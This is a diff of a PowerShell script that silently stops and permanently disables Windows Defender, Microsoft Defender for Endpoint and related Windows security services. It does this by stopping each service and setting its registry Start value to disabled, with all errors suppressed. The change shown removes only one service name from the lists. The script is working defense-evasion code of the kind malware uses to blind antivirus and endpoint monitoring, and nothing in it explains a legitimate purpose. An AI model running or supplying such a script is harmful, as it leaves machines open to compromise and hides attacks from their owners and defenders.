@@ -1,5 +1,5 @@
 $ErrorActionPreference = 'SilentlyContinue'
-foreach ($svc in @('WinDefend','WdNisSvc','WdFilter','WdBoot','WdNisDrv','MDCoreSvc','Sense','SecurityHealthService','wscsvc','MsSecCore','MsSecFlt','MsSecWfp','webthreatdefsvc','webthreatdefusersvc','wtd','SgrmBroker','SgrmAgent')) {
+foreach ($svc in @('WinDefend','WdNisSvc','WdFilter','WdNisDrv','MDCoreSvc','Sense','SecurityHealthService','wscsvc','MsSecCore','MsSecFlt','MsSecWfp','webthreatdefsvc','webthreatdefusersvc','wtd','SgrmBroker','SgrmAgent')) {
     try { & sc.exe stop $svc 2>&1 | Out-Null } catch {}
 }
 Start-Sleep -Seconds 3
@@ -14,7 +14,7 @@ foreach ($d in @("$env:ProgramFiles\Windows Defender", "$env:ProgramFiles\Window
         catch {}
     } else {}
 }
-foreach ($s in @('WinDefend','WdFilter','WdNisDrv','WdBoot','WdNisSvc','MDCoreSvc','MsSecFlt','MsSecWfp','MsSecCore','SecurityHealthService','Sense','wscsvc','webthreatdefsvc','webthreatdefusersvc','wtd','SgrmAgent','SgrmBroker')) {
+foreach ($s in @('WinDefend','WdFilter','WdNisDrv','WdNisSvc','MDCoreSvc','MsSecFlt','MsSecWfp','MsSecCore','SecurityHealthService','Sense','wscsvc','webthreatdefsvc','webthreatdefusersvc','wtd','SgrmAgent','SgrmBroker')) {
     try {
         Set-ItemProperty -LiteralPath ('HKLM:\SYSTEM\CurrentControlSet\Services\' + $s) -Name Start -Value 4 -Type DWord -Force -ErrorAction Stop
     } catch {}
